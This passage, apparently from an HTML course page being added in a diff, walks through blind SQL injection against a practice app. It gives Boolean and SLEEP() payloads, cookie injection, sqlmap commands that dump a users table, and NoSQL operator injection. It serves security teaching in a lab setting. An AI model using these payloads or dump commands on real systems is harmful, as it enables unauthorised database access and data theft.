+<div class="f"><div class="fl act">ACTION</div><p>Now enter <code>111</code> (a non-existent ID).</p></div>
+<div class="f"><div class="fl obs">EXPECTED OBSERVATION</div><p>OVWA responds: "User ID is MISSING from the database."</p></div>
+<div class="f"><div class="fl pro">WHAT DOES THIS PROVE?</div><p>We have established two possible application states: Valid condition &#8594; EXISTS vs Invalid condition &#8594; MISSING. That is important because blind SQLi needs an observable difference.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">2</span><h4>Boolean Test</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Enter the following:</p></div>
+<div class="f"><div class="fl pay">PAYLOAD</div><div class="cb"><div class="ct"><span class="la">SQLi Payload</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>111' <span class="kw">OR</span> 1=1<span class="cm">-- -</span></pre></div></div>
+<div class="f"><div class="fl why">WHY ARE WE DOING THIS?</div><p>The important component is <code>1=1</code> which is always TRUE.</p></div>
+<div class="f"><div class="fl int">WHAT HAPPENS INTERNALLY?</div><div class="dia">Original condition OR 1 = 1
+
+Since 1 = 1 is TRUE, the resulting condition evaluates true
+even though 111 itself is not a valid user.</div></div>
+<div class="f"><div class="fl obs">EXPECTED OBSERVATION</div><p>111 alone: "User ID is MISSING from the database."  With the payload: "User ID exists in the database." This demonstrates the basic principle of Boolean-based blind SQL injection.</p></div>
+<div class="f"><div class="fl pro">WHAT DOES THIS PROVE?</div><p>We are not receiving database names, table names, usernames, or passwords directly. Instead we are learning TRUE or FALSE. The attacker can ask progressively more specific questions and infer information one condition at a time.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">3</span><h4>Time-Based SQL Injection</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Test timing using MySQL SLEEP() function:</p></div>
+<div class="f"><div class="fl pay">PAYLOAD</div><div class="cb"><div class="ct"><span class="la">SQLi Payload</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>1' <span class="kw">AND</span> <span class="st">SLEEP(5)</span>#</pre></div></div>
+<div class="f"><div class="fl int">WHAT HAPPENS INTERNALLY?</div><div class="dia">Request
+   &#8595;
+SQL injection
+   &#8595;
+Database executes SLEEP(5)
+   &#8595;
+Database waits ~5 seconds
+   &#8595;
+Application response arrives later
+
+Compare:
+Normal request &#8594; quick response
+SLEEP(5) &#8594; approximately 5-second delay</div></div>
+<div class="f"><div class="fl obs">EXPECTED OBSERVATION</div><p>You may see "User ID is MISSING from the database." after approximately five seconds. For time-based SQLi, the signal is TIME, not page content. A payload producing a controlled delay can still demonstrate that the database evaluated the timing expression.</p></div>
+</div></div>
+
+<!-- 05 BLIND MEDIUM -->
+<h2 class="st" id="blind-med">05 - OVWA Blind SQL Injection - MEDIUM</h2>
+<p>At Medium we moved away from only typing payloads into the browser. We used Burp Suite.</p>
+<div class="dia">Browser
+   &#8595;
+Burp Proxy
+   &#8595;
+Capture HTTP request
+   &#8595;
+Repeater
+   &#8595;
+Modify id
+   &#8595;
+Observe response</div>
+
+<div class="tc"><div class="tc-h"><span class="sn">4</span><h4>Capture the Medium Request</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Set Security: Medium. Open SQL Injection (Blind). Submit normal: <code>1</code>. Capture the request using Burp.</p></div>
+<div class="f"><div class="fl pay">CAPTURED REQUEST</div><div class="cb"><div class="ct"><span class="la">HTTP Request</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>POST /vulnerabilities/sqli_blind/ HTTP/1.1
+Host: ovwa.offenso.local
+Cookie: security=medium; PHPSESSID=...
+Content-Type: application/x-www-form-urlencoded
+
+id=1&amp;Submit=Submit</pre></div></div>
+<div class="f"><div class="fl int">WHAT HAPPENS INTERNALLY?</div><p>We now know: HTTP method = POST, Injection candidate = id, Security context = medium.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">5</span><h4>Manual Timing Test in Repeater</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Right-click the captured request: Send to Repeater. Modify the id parameter:</p></div>
+<div class="f"><div class="fl pay">TIMING TEST</div><div class="cb"><div class="ct"><span class="la">HTTP POST Body</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>id=1 <span class="kw">AND</span> <span class="st">SLEEP(5)</span>&amp;Submit=Submit</pre></div></div>
+<div class="f"><div class="fl obs">EXPECTED OBSERVATION</div><p>Compare the response time against a normal request <code>id=1&amp;Submit=Submit</code>. Normal: fast. Timing expression: slower due to database evaluating the delay.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">6</span><h4>Save Clean Request for SQLMap</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Before saving, restore the request to a clean baseline: <code>id=1&amp;Submit=Submit</code>. Do NOT save the SLEEP payload.</p></div>
+<div class="f"><div class="fl why">WHY?</div><p>We want SQLMap to receive the legitimate request and perform its own detection.</p></div>
+<div class="f"><div class="fl act">ACTION</div><p>From Burp Repeater: Raw request &rarr; Save/Copy to file. Save as: <code>C:\SQLi-Lab\blind-medium.txt</code></p></div>
+</div></div>
+
+<!-- 06 SQLMAP SETUP -->
+<h2 class="st" id="sqlmap-setup">06 - SQLMap on Windows</h2>
+<p>You did not have Kali available for this practical, so SQLMap was installed directly on the Windows host.</p>
+
+<div class="tc"><div class="tc-h"><span class="sn">7</span><h4>Verify Python</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">COMMAND</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python --version</pre></div></div>
+<div class="f"><div class="fl why">WHY?</div><p>If python is not recognized, try: <code>py --version</code>. SQLMap is Python-based, so Python must be available.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">8</span><h4>Verify Git</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">COMMAND</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>git --version</pre></div></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">9</span><h4>Clone SQLMap</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">COMMANDS</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>cd $HOME\Desktop
+git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git
+cd sqlmap</pre></div></div>
+<div class="f"><div class="fl obs">YOUR ENVIRONMENT</div><p>Actual path: <code>C:\Users\jith\OneDrive\Desktop\sqlmap</code></p>
+<p>Verified files inside: sqlmap.py, sqlmap.conf, sqlmapapi.py, data\, lib\, plugins\, tamper\</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">10</span><h4>Verify SQLMap Version</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">COMMAND</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py --version</pre></div></div>
+<div class="f"><div class="fl obs">EXPECTED OUTPUT</div><p><code>1.10.7.178#dev</code></p>
+<p>Python &#10003; &nbsp; SQLMap &#10003; &nbsp; Windows environment &#10003;</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">11</span><h4>Create SQLi Lab Directory and Save Request</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">COMMANDS</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>mkdir C:\SQLi-Lab</pre></div></div>
+<div class="f"><div class="fl act">SAVE REQUEST</div><p>From Burp Repeater: Raw request &rarr; Save to <code>C:\SQLi-Lab\blind-medium.txt</code></p></div>
+<div class="f"><div class="fl act">VERIFY FILE</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>dir C:\SQLi-Lab
+Get-Content C:\SQLi-Lab\blind-medium.txt</pre></div></div>
+<div class="f"><div class="fl obs">VERIFY CONTENT</div><p>The file must contain: POST request, Host, Cookie, Content-Type, POST body with <code>security=medium</code> and <code>id=1&amp;Submit=Submit</code>.</p></div>
+</div></div>
+<!-- 07 SQLMAP DETECTION & ENUMERATION -->
+<h2 class="st" id="sqlmap-enum">07 - SQLMap Detection and Enumeration</h2>
+
+<div class="tc"><div class="tc-h"><span class="sn">12</span><h4>SQLMap Detection Command</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">COMMAND</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>cd C:\Users\jith\OneDrive\Desktop\sqlmap
+python .\sqlmap.py -r "C:\SQLi-Lab\blind-medium.txt" -p id</pre></div></div>
+<div class="f"><div class="fl why">BREAKDOWN</div>
+<table class="ctbl"><tr><th>Option</th><th>Meaning</th></tr><tr><td><code>python .\sqlmap.py</code></td><td>Run SQLMap</td></tr><tr><td><code>-r</code></td><td>Read complete HTTP request from file</td></tr><tr><td><code>blind-medium.txt</code></td><td>Our Burp-captured request</td></tr><tr><td><code>-p id</code></td><td>Specifically test the id parameter</td></tr></table></div>
+<div class="f"><div class="fl int">WHAT HAPPENS INTERNALLY?</div><div class="dia">Burp request
+     &#8595;
+SQLMap loads it
+     &#8595;
+Reproduces HTTP request
+     &#8595;
+Changes id parameter values
+     &#8595;
+Compares responses</div></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">13</span><h4>DBMS Detection</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl obs">SQLMAP OUTPUT</div><p>SQLMap suspected MySQL. It asked:</p><p><code>"it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n]"</code></p></div>
+<div class="f"><div class="fl act">RESPONSE</div><p>Select: <code>y</code> (accept MySQL fingerprint, concentrate on MySQL-specific tests). It then asked whether to include additional MySQL tests. Again select: <code>y</code>.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">14</span><h4>Boolean SQLi Confirmed</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl obs">SQLMAP OUTPUT</div><div class="cb"><div class="ct"><span class="la">SQLMap Result</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Parameter: id (POST)
+
+Type: boolean-based blind
+
+Title:
+AND boolean-based blind - WHERE or HAVING clause
+
+Payload:
+id=1 AND 3152=3152&amp;Submit=Submit</pre></div></div>
+<div class="f"><div class="fl int">INTERPRETATION</div><p>Do not teach students that <code>3152</code> has special significance. It does not. SQLMap generated an equality: <code>3152 = 3152</code> which is simply TRUE. SQLMap learned: Condition TRUE &#8594; "User ID exists in the database." vs Condition FALSE &#8594; Different response. SQLMap automated the Boolean oracle.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">15</span><h4>Time-Based SQLi Confirmed</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl obs">SQLMAP OUTPUT</div><div class="cb"><div class="ct"><span class="la">SQLMap Result</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Type: time-based blind
+
+Title:
+MySQL &gt;= 5.0.12 OR time-based blind (SLEEP)
+
+Payload:
+id=1 OR SLEEP(5)&amp;Submit=Submit</pre></div></div>
+<div class="f"><div class="fl pro">WHAT THIS PROVES</div><p>Our manual observation was independently confirmed by SQLMap. Medium supported both: Boolean-based blind &#10003; and Time-based blind &#10003;</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">16</span><h4>Environment Fingerprinting</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl obs">SQLMAP OUTPUT</div><p>Web server: Linux Ubuntu | Web app technology: Apache 2.4.58 | Back-end DBMS: MySQL &gt;= 5.0.12 (MariaDB fork)</p></div>
+<div class="f"><div class="fl int">ARCHITECTURE</div><div class="dia">Windows Host (your machine)
+    &#8595;
+HTTP
+    &#8595;
+OVWA
+    &#8595;
+Ubuntu
+    &#8595;
+Apache
+    &#8595;
+Web application
+    &#8595;
+MariaDB/MySQL
+
+Your attack machine being Windows is irrelevant
+to whether the target database is MySQL on Linux.</div></div>
+</div></div>
+
+<div class="ib key"><strong>IMPORTANT LESSON</strong>The progression behind SQLMap commands is more important than memorizing them: <code>-p id</code> "Is THIS parameter vulnerable?" &#8594; <code>--dbs</code> "What databases can the injection reveal?" &#8594; <code>-D ovwa --tables</code> "What tables exist?" &#8594; <code>-T users --columns</code> "What is the structure?" &#8594; <code>--dump</code> "What records can be retrieved?"</div>
+
+<div class="tc"><div class="tc-h"><span class="sn">17</span><h4>Enumerate Databases</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">COMMAND</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py -r "C:\SQLi-Lab\blind-medium.txt" -p id --dbs</pre></div></div>
+<div class="f"><div class="fl obs">RESULT</div><p>Databases found: <code>information_schema</code>, <code>ovwa</code>. The relevant application database was: <code>ovwa</code>.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">18</span><h4>Enumerate Tables</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">COMMAND</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py -r "C:\SQLi-Lab\blind-medium.txt" -p id -D ovwa --tables</pre></div></div>
+<div class="f"><div class="fl obs">RESULT</div><p>Tables found: <code>guestbook</code>, <code>users</code>.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">19</span><h4>Enumerate Columns</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">COMMAND</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py -r "C:\SQLi-Lab\blind-medium.txt" -p id -D ovwa -T users --columns</pre></div></div>
+<div class="f"><div class="fl obs">RESULT</div><p>SQLMap identified eight columns including: <code>user_id</code>, <code>user</code>, <code>password</code>, <code>first_name</code>, and more.</p></div>
+<div class="f"><div class="fl pro">PROGRESSION</div><p>Injection &#8594; Database &#8594; Table &#8594; Columns</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">20</span><h4>Dump the Table</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">COMMAND</div><div class="cb"><div class="ct"><span class="la">PowerShell</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py -r "C:\SQLi-Lab\blind-medium.txt" -p id -D ovwa -T users --dump</pre></div></div>
+<div class="f"><div class="fl obs">RESULT</div><p>SQLMap inferred five records from the users table. This is particularly interesting because this is blind SQL injection - the application did not directly print database records, yet SQLMap could infer information by repeatedly interacting with the blind SQLi oracle.</p></div>
+<div class="f"><div class="fl int">WHAT HAPPENS INTERNALLY?</div><div class="dia">Question &#8594; TRUE/FALSE
+Question &#8594; TRUE/FALSE
+Question &#8594; TRUE/FALSE
+... repeated many times ...
+&#8594;
+Information reconstructed
+
+That is why blind extraction is much slower
+than direct UNION-based extraction.</div></div>
+<div class="f"><div class="fl mis">IMPORTANT DISTINCTION</div><p>SQL Injection: obtained stored database value. Password/hash cracking: separate post-extraction activity. Cracking is not what makes it SQL injection.</p></div>
+</div></div>
+<!-- 08 BLIND HIGH -->
+<h2 class="st" id="blind-high">08 - OVWA Blind SQL Injection - HIGH</h2>
+<p>This was one of the best practical lessons. We initially saw:</p>
+<div class="cb"><div class="ct"><span class="la">HTTP Request</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>POST /vulnerabilities/sqli_blind/cookie-input.php
+id=1&amp;Submit=Submit</pre></div>
+<p>The server responded with:</p>
+<div class="cb"><div class="ct"><span class="la">HTTP Response Header</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Set-Cookie: id=1</pre></div>
+
+<div class="sc"><div class="sc-h"><h4>Simulation - High Cookie Data Flow</h4></div>
+<div class="sc-b">
+<div class="sf" id="highFlow">
+<div class="sn2">User enters ID</div><span class="sa">&rarr;</span>
+<div class="sn2">POST cookie-input.php</div><span class="sa">&rarr;</span>
+<div class="sn2">Set-Cookie: id=1</div><span class="sa">&rarr;</span>
+<div class="sn2">Browser stores cookie</div><span class="sa">&rarr;</span>
+<div class="sn2">GET /sqli_blind/</div><span class="sa">&rarr;</span>
+<div class="sn2 hi">Cookie: id=1</div><span class="sa">&rarr;</span>
+<div class="sn2">SQL query</div>
+</div>
+<div class="ib key" style="margin-top:12px"><strong>INJECTION SOURCE DISCOVERED</strong>Cookie: id is the actual injection point, not the POST body.</div>
+<div class="sf" style="margin-top:12px">
+<div class="sn2 dn">Upgrade-Insecure-Requests: 1</div><span class="sa">&rarr;</span>
+<div class="sn2">Not part of vulnerable data flow</div>
+</div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">21</span><h4>Locate the Actual Vulnerable Input</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">DISCOVERY</div><p>We captured:</p><div class="cb"><div class="ct"><span class="la">HTTP Request</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>GET /vulnerabilities/sqli_blind/ HTTP/1.1
+Host: ovwa.offenso.local
+Cookie: id=1; security=high; PHPSESSID=...</pre></div></div>
+<div class="f"><div class="fl int">THE HIGH FLOW</div><div class="dia">Input page
+   &#8595;
+POST id=1
+   &#8595;
+cookie-input.php
+   &#8595;
+Set-Cookie: id=1
+   &#8595;
+Browser stores cookie
+   &#8595;
+GET /sqli_blind/
+   &#8595;
+Cookie: id=1
+   &#8595;
+Application
+   &#8595;
+SQL query
+
+Therefore: The High injection source was the id cookie.</div></div>
+<div class="f"><div class="fl mis">LESSON</div><p>Do not inject into random locations merely because you can modify them in Burp. First determine: which attacker-controlled value actually reaches the vulnerable sink? In this case: Cookie: id= was the meaningful input.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">22</span><h4>Burp Repeater - Establish Baseline</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Send the GET request to Repeater. Test the id cookie value.</p></div>
+<div class="f"><div class="fl pay">BASELINE</div><div class="cb"><div class="ct"><span class="la">Cookie</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Cookie: id=1; security=high; PHPSESSID=...</pre></div></div>
+<div class="f"><div class="fl act">COMPARE</div><p>Then test a non-existent value: <code>Cookie: id=99999; security=high; PHPSESSID=...</code> This establishes the application's EXISTS vs MISSING behaviour.</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">23</span><h4>Manual Boolean-Based High Test</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Manipulate the <strong>id cookie</strong>, not the POST body.</p></div>
+<div class="f"><div class="fl pay">TRUE TEST</div><div class="cb"><div class="ct"><span class="la">Cookie Value</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Cookie: id=1' <span class="kw">AND</span> <span class="st">'1'</span>=<span class="st">'1'</span>#</pre></div></div>
+<div class="f"><div class="fl pay">FALSE TEST</div><div class="cb"><div class="ct"><span class="la">Cookie Value</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Cookie: id=1' <span class="kw">AND</span> <span class="st">'1'</span>=<span class="st">'2'</span>#</pre></div></div>
+<div class="f"><div class="fl int">INTERPRETATION</div><p>TRUE: '1'='1' &#8594; TRUE. FALSE: '1'='2' &#8594; FALSE. Compare the application responses. The purpose is not memorizing these strings. The purpose is: can I control database truth evaluation through the cookie value?</p></div>
+</div></div>
+
+<div class="tc"><div class="tc-h"><span class="sn">24</span><h4>High Time-Based Test</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Test timing through the same cookie injection point.</p></div>
+<div class="f"><div class="fl pay">PAYLOAD</div><div class="cb"><div class="ct"><span class="la">Cookie Value</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Cookie: id=1' <span class="kw">AND</span> <span class="st">SLEEP(5)</span>#</pre></div></div>
+<div class="f"><div class="fl obs">EXPECTED OBSERVATION</div><p>Request sent &#8594; approximately 5-second delay &#8594; application returned an error-like response. This is still useful evidence because time-based blind SQLi signal = controlled response delay.</p></div>
+</div></div>
+
+<div class="ib suc"><strong>PRACTICAL CONCLUSION - BLIND HIGH</strong>Blind High manual Boolean testing &#10003;<br>Blind High manual time-based testing &#10003;<br>Blind High injection source found &#10003; (Cookie: id)<br>Blind High SQLMap automation &#10007; (Not successfully configured/verified)</div>
+
+<div class="ib dan"><strong>IMPORTANT CORRECTION</strong>Do NOT write that SQLMap successfully dumped the High database. It did not. Our High SQLMap attempt did not correctly target the cookie injection point. SQLMap ended up treating the wrong part of the request as the injectable parameter and generated many 404 responses. There is an important distinction between: manual vulnerability confirmed vs automation successfully configured.</div>
+
+<h3 class="sb">Complete Blind SQLi Sequence</h3>
+<div class="dia">BLIND LOW
+   &#9474;
+   &#9500;&#9472; Normal valid/invalid IDs
+   &#9500;&#9472; Boolean TRUE behaviour
+   &#9492;&#9472; SLEEP timing behaviour
+   &#8595;
+BLIND MEDIUM
+   &#9474;
+   &#9500;&#9472; Capture POST request
+   &#9500;&#9472; Burp Repeater
+   &#9500;&#9472; Manual timing observation
+   &#9500;&#9472; Save clean request
+   &#9500;&#9472; Install/run SQLMap on Windows
+   &#9500;&#9472; SQLMap detects Boolean SQLi
+   &#9500;&#9472; SQLMap detects Time-based SQLi
+   &#9500;&#9472; Fingerprint MySQL/MariaDB
+   &#9500;&#9472; --dbs
+   &#9500;&#9472; -D ovwa --tables
+   &#9500;&#9472; -D ovwa -T users --columns
+   &#9492;&#9472; -D ovwa -T users --dump
+   &#8595;
+BLIND HIGH
+   &#9474;
+   &#9500;&#9472; Discover cookie-input.php
+   &#9500;&#9472; Observe Set-Cookie: id=1
+   &#9500;&#9472; Locate Cookie: id=1
+   &#9500;&#9472; Identify cookie as injection source
+   &#9500;&#9472; Burp Repeater
+   &#9500;&#9472; Boolean TRUE/FALSE test
+   &#9500;&#9472; Time-based SLEEP test
+   &#9492;&#9472; SQLMap automation not successfully verified</div>
+<!-- 09 NOSQL -->
+<h2 class="st" id="nosql">09 - NoSQL Fundamentals</h2>
+<h3 class="sb">Why learn NoSQL after SQL injection?</h3>
+<p>Ask: if the application does not use SQL, does that mean injection attacks disappear? No. SQL databases and NoSQL databases use different data/query models, but applications can still unsafely allow user input to influence query semantics.</p>
+
+<h4>SQL Database Recap</h4>
+<table class="ctbl"><tr><th>Characteristic</th><th>SQL</th></tr><tr><td>Structure</td><td>Tables, Rows, Columns, Relations</td></tr><tr><td>Language</td><td>SQL</td></tr><tr><td>Examples</td><td>MySQL, PostgreSQL, SQL Server, Oracle, SQLite</td></tr></table>
+<div class="cb"><div class="ct"><span class="la">SQL Query</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre><span class="kw">SELECT</span> * <span class="kw">FROM</span> users
+<span class="kw">WHERE</span> username = <span class="st">'bob'</span>;</pre></div>
+
+<h4>What is NoSQL?</h4>
+<p>NoSQL broadly refers to non-relational database approaches. A document-oriented database such as MongoDB may represent a user more like:</p>
+<div class="cb"><div class="ct"><span class="la">MongoDB Document</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>{
+  "_id": 2,
+  "username": "bob",
+  "role": "user"
+}</pre></div>
+<p>Instead of thinking: Table &#8594; Row &#8594; Column, think: Collection &#8594; Documents &#8594; Fields.</p>
+<div class="cb"><div class="ct"><span class="la">MongoDB Query Concept</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>db.users.find({
+    username: "bob"
+})</pre></div>
+
+<div class="ib why"><strong>KEY POINT</strong>NoSQL is useful for flexible document structures, horizontal scaling, or data models that do not map naturally onto conventional relational tables. But: NoSQL &#8800; automatically secure. Changing the database technology does not remove the fundamental problem of interpreting untrusted input incorrectly.</div>
+
+<h3 class="sb">What is NoSQL Injection?</h3>
+<p>Suppose an application expects <code>username = bob</code> and <code>password = secret</code> and conceptually creates:</p>
+<div class="cb"><div class="ct"><span class="la">Conceptual Query</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>db.users.findOne({
+    username: userInput,
+    password: passwordInput
+})</pre></div>
+<p>The safe expectation is: INPUT &#8594; VALUE. But if the application/parser permits attacker-controlled structures or operators to influence the query, we can get NoSQL injection.</p>
+
+<h4>NoSQL Operators</h4>
+<table class="ctbl"><tr><th>Operator</th><th>Meaning</th><th>Example</th></tr><tr><td><code>$ne</code></td><td>not equal</td><td><code>{ username: { $ne: "" } }</code></td></tr><tr><td><code>$gt</code></td><td>greater than</td><td><code>{ age: { $gt: 18 } }</code></td></tr><tr><td><code>$regex</code></td><td>regular expression matching</td><td><code>{ username: { $regex: ".*" } }</code></td></tr><tr><td><code>$in</code></td><td>value contained in a set</td><td><code>{ role: { $in: ["admin"] } }</code></td></tr></table>
+
+<h4>Real-World Login Scenario</h4>
+<div class="dia">POST /login
+
+username=bob
+password=hello
+
+Developer expects:
+{
+    username: "bob",
+    password: "hello"
+}
+
+But if framework parses attacker input into an object/operator:
+{
+    username: "bob",
+    password: { someOperator: someValue }
+}
+
+Now the meaning has changed.
+Developer wanted: password == supplied password
+Database receives: evaluate this operator expression
+
+That is analogous to SQL injection's fundamental problem:</div>
+
+<div class="ib key"><strong>SHARED PRINCIPLE</strong>ATTACKER-CONTROLLED DATA &#8594; CROSSES TRUST BOUNDARY &#8594; BECOMES QUERY LOGIC. This applies to both SQL and NoSQL.</div>
+
+<h4>SQL Injection vs NoSQL Injection</h4>
+<table class="ctbl"><tr><th></th><th>SQL Injection</th><th>NoSQL Injection</th></tr><tr><td><strong>Targets</strong></td><td>SQL query semantics</td><td>NoSQL query semantics</td></tr><tr><td><strong>Common in</strong></td><td>Relational DB-backed apps</td><td>NoSQL-backed apps</td></tr><tr><td><strong>Manipulated</strong></td><td>SQL syntax (WHERE, UNION, comments)</td><td>Query objects/operators/expressions</td></tr><tr><td><strong>Can cause</strong></td><td>Auth bypass / data disclosure</td><td>Auth bypass / data disclosure</td></tr><tr><td><strong>Critical defense</strong></td><td>Parameterized queries</td><td>Strict input typing/schema/query construction</td></tr></table>
+
+<!-- SIMULATION: SQL vs NoSQL -->
+<div class="sc"><div class="sc-h"><h4>Simulation - SQL vs NoSQL Injection</h4></div>
+<div class="sc-b">
+<div style="display:grid;grid-template-columns:1fr 1fr;gap:16px">
+<div style="padding:16px;border:1px solid var(--border);border-radius:8px;background:var(--bg)">
+<h4 style="color:var(--cyan);font-size:13px;margin-bottom:8px">SQL</h4>
+<div class="dia" style="font-size:11px;margin:0;border:none;padding:10px">Input
+ &#8595;
+SQL string construction
+ &#8595;
+SQL semantics</div>
+</div>
+<div style="padding:16px;border:1px solid var(--border);border-radius:8px;background:var(--bg)">
+<h4 style="color:var(--purple);font-size:13px;margin-bottom:8px">NoSQL</h4>
+<div class="dia" style="font-size:11px;margin:0;border:none;padding:10px">Input
+ &#8595;
+Query object/operator
+ &#8595;
+NoSQL semantics</div>
+</div>
+</div>
+<div class="ib key" style="margin-top:12px"><strong>FINAL SHARED LESSON</strong>UNTRUSTED INPUT &#8594; becomes &#8594; QUERY LOGIC. Different query language, same fundamental trust-boundary problem.</div>
+</div></div>
+
+<div class="ib why"><strong>WHY THESE VULNERABILITIES EXIST</strong>Do not teach: "SQL injection exists because developers forgot to block '." That is too shallow. The deeper problem: The application failed to preserve the boundary between instructions and untrusted data. For SQL: SQL instructions + user data must remain logically separated. For NoSQL: query structure/operators + user values must also remain separated.</div>
+<!-- 10 PORTSWIGGER LABS -->
+<h2 class="st" id="ps-labs">10 - PortSwigger SQL Injection Labs</h2>
+<p>These five labs form a particularly good progression from simple Boolean oracles to out-of-band data exfiltration.</p>
+
+<table class="ctbl"><tr><th>Lab</th><th>Technique</th><th>Observable Signal</th></tr>
+<tr><td>1. Conditional Responses</td><td>Boolean-based Blind SQLi</td><td>Welcome back / no Welcome back</td></tr>
+<tr><td>2. Conditional Errors</td><td>Error-based Boolean SQLi</td><td>HTTP 500 / HTTP 200</td></tr>
+<tr><td>3. Visible Error-Based</td><td>CAST error data leak</td><td>Verbose DB error contains data</td></tr>
+<tr><td>4. OOB Interaction</td><td>Out-of-band DNS/HTTP</td><td>Burp Collaborator interaction</td></tr>
+<tr><td>5. OOB Data Exfiltration</td><td>OOB + data in hostname</td><td>Secret embedded in DNS query</td></tr></table>
+
+<!-- LAB 1 -->
+<div class="lc" id="ps-lab1">
+<div class="lc-t"><h3>Lab 1: Blind SQL Injection with Conditional Responses</h3>
+<div class="lm">
+<span><b>Technique:</b> Boolean-based Blind SQLi</span>
+<span><b>Injection Point:</b> TrackingId Cookie</span>
+<span><b>Signal:</b> "Welcome back"</span>
+<span><b>Objective:</b> Recover administrator password</span>
+</div></div>
+<div class="lc-b">
+
+<div class="tc"><div class="tc-h"><span class="sn">1</span><h4>Capture the TrackingId</h4></div>
+<div class="tc-b">
+<div class="f"><div class="fl act">ACTION</div><p>Open the lab using Burp's browser. Go to: Proxy &#8594; HTTP history. Find: GET / containing: <code>Cookie: TrackingId=xyz; session=...</code> Send it to Repeater.</p></div>
+<div class="f"><div class="fl why">WHY?</div><p>The lab tells us that TrackingId reaches a SQL query. Our attack surface is: TrackingId &#8594; SQL query.</p></div>
+</div></div>
+
